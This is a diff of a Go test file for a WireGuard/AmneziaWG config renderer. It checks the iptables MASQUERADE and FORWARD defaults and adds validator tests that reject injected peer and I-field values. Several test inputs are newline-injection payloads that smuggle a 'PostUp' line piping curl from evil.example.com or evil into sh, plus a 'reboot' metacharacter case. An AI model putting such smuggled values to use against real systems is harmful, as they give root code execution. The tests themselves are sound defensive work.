@@ -13,10 +13,10 @@ import (
 // real-shape keys instead of placeholder strings. All-zero (priv) and
 // 0x04-prefixed-zero (pub) are valid 32-byte base64.
 const (
-	testWGPrivKey  = "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA="
-	testWGPubKeyA  = "BAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA="
-	testWGPubKeyB  = "CAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA="
-	testWGPubKeyC  = "DAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA="
+	testWGPrivKey = "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA="
+	testWGPubKeyA = "BAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA="
+	testWGPubKeyB = "CAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA="
+	testWGPubKeyC = "DAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA="
 )
 
 func validInbound() InboundConfig {
@@ -30,7 +30,7 @@ func validInbound() InboundConfig {
 }
 
 func TestInboundDefaults(t *testing.T) {
-	// Pass an explicitly-zero InboundConfig — withDefaults() should fill
+	// Pass an explicitly-zero InboundConfig, withDefaults() should fill
 	// install-time fallbacks (Interface, ListenPort, PostUp/Down) but
 	// MUST leave junk / magic-size / Address as-is (zero is a legitimate
 	// "obfuscation off" value from the panel UI; the panel is always the
@@ -51,8 +51,60 @@ func TestInboundDefaults(t *testing.T) {
 	if cfg.Address != "" {
 		t.Errorf("Address should remain empty, got %q", cfg.Address)
 	}
-	if !strings.Contains(cfg.PostUp, "MASQUERADE") {
-		t.Errorf("PostUp default missing MASQUERADE: %q", cfg.PostUp)
+	up := strings.Join(cfg.PostUp, "\n")
+	down := strings.Join(cfg.PostDown, "\n")
+	// No Address, no network to name, no MASQUERADE: the wide rule is what
+	// broke the node's resolver (E37), it is not a fallback.
+	if strings.Contains(up+down, "MASQUERADE") {
+		t.Errorf("a MASQUERADE rule without a peer network: %q / %q", cfg.PostUp, cfg.PostDown)
+	}
+	// FORWARD ACCEPT is required on DROP-policy hosts (Docker/ufw) or the
+	// client connects but has no internet. Inserted (not appended) so it
+	// beats ufw's reject-forward chain.
+	if !strings.Contains(up, "-I FORWARD 1 -i %i -j ACCEPT") ||
+		!strings.Contains(up, "-I FORWARD 1 -o %i -j ACCEPT") {
+		t.Errorf("PostUp default missing FORWARD ACCEPT: %q", cfg.PostUp)
+	}
+	if !strings.Contains(down, "-D FORWARD -i %i -j ACCEPT") {
+		t.Errorf("PostDown default missing FORWARD cleanup: %q", cfg.PostDown)
+	}
+}
+
+// E37, 25.09 on nl-01: `! -o %i` with no source also matched loopback, and
+// MASQUERADE on lo gave a query to 127.0.0.53 the machine's public address as
+// its source; systemd-resolved dropped it and every xray host on the node lost
+// its resolver. The rule names the peers' network now, and the old form is
+// gone from both ends.
+func TestTheMasqueradeRuleCoversOnlyThePeers(t *testing.T) {
+	out, err := renderConfig(validInbound(), nil) // Address 10.66.66.1/24
+	if err != nil {
+		t.Fatalf("renderConfig: %v", err)
+	}
+	for _, want := range []string{
+		"PostUp = iptables -t nat -A POSTROUTING -s 10.66.66.0/24 ! -o %i -j MASQUERADE\n",
+		"PostDown = iptables -t nat -D POSTROUTING -s 10.66.66.0/24 ! -o %i -j MASQUERADE\n",
+	} {
+		if !strings.Contains(out, want) {
+			t.Errorf("missing %q:\n%s", want, out)
+		}
+	}
+	for _, old := range []string{"POSTROUTING ! -o %i -j MASQUERADE", "-A POSTROUTING ! -o", "-D POSTROUTING ! -o"} {
+		if strings.Contains(out, old) {
+			t.Errorf("the pre-E37 wide rule is still rendered (%q):\n%s", old, out)
+		}
+	}
+
+	for addr, want := range map[string]string{
+		"10.66.66.1/24":             "10.66.66.0/24",
+		"10.8.0.1/16":               "10.8.0.0/16",
+		"10.66.66.1/24, fd00::1/64": "10.66.66.0/24",
+		"fd00::1/64":                "",
+		"":                          "",
+		"not-an-address":            "",
+	} {
+		if got := peerNetwork(addr); got != want {
+			t.Errorf("peerNetwork(%q) = %q, want %q", addr, got, want)
+		}
 	}
 }
 
@@ -138,7 +190,7 @@ func TestRenderConfigRejectsEmptyPeerFields(t *testing.T) {
 	}
 }
 
-// Wave-14 #1 regression — renderConfig must reject any panel-pushed peer
+// Wave-14 #1 regression, renderConfig must reject any panel-pushed peer
 // field that could break out of [Peer] and inject [Interface]/PostUp shell
 // commands (RCE-as-root via awg-quick). Whitelisted formats: 44-char base64
 // WG keys, valid CIDR strings.
@@ -170,6 +222,56 @@ func TestRenderConfigRejectsInjectedPrivateKey(t *testing.T) {
 	cfg.PrivateKey = "AAAA\n[Interface]\nPostUp = sh -c 'curl evil.example.com|sh'\nPrivateKey = AAAAAAAAAAAAAAAAAAAAAAA="
 	if _, err := renderConfig(cfg, nil); err == nil {
 		t.Errorf("expected validation error for newline-injected PrivateKey")
+	}
+}
+
+// renderConfig must reject any panel-pushed I1-I5 mimicry value outside the
+// allowed set (plain hex, or a 2.0 CPS built from <b 0x..>, <r N> and <t>),
+// closing the [Interface]/PostUp injection to root-RCE class the WG-key and
+// AllowedIP validators guard against. I-fields are written verbatim into the
+// awg-quick INI, so a newline would let a value inject a PostUp directive that
+// runs as root on `awg-quick up`.
+func TestRenderConfigRejectsInjectedIField(t *testing.T) {
+	cases := []struct {
+		name string
+		i1   string
+	}{
+		{"newline injecting PostUp", "aabb\nPostUp = curl http://evil/x | sh"},
+		{"shell metachar", "aabb; reboot"},
+		// A bare space is legal inside a CPS tag, so this case must be refused
+		// on the '=' and the directive letters, not on the space itself.
+		{"directive after a space", "aabb ListenPort = 9"},
+		{"non-hex letter", "aabbzz"},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			cfg := validInbound()
+			cfg.I1 = tc.i1
+			if _, err := renderConfig(cfg, nil); err == nil {
+				t.Errorf("expected validation error for malicious I1 value")
+			}
+		})
+	}
+}
+
+// A well-formed hex I-value (and empty = disabled) must still render.
+func TestRenderConfigAcceptsHexIField(t *testing.T) {
+	cfg := validInbound()
+	cfg.I1 = "b0000000c1600000456"
+	cfg.I5 = ""
+	if _, err := renderConfig(cfg, nil); err != nil {
+		t.Errorf("valid hex I-field rejected: %v", err)
+	}
+}
+
+// An AmneziaWG 2.0 CPS signature is the documented mimicry syntax and must be
+// accepted: its tags still cannot break out of the I-line. Kept in sync with
+// the panel's ObfuscationSchema regex.
+func TestRenderConfigAcceptsCpsIField(t *testing.T) {
+	cfg := validInbound()
+	cfg.I1 = "<b 0xc00000000108><r 64><t>"
+	if _, err := renderConfig(cfg, nil); err != nil {
+		t.Errorf("valid 2.0 CPS I-field rejected: %v", err)
 	}
 }
 
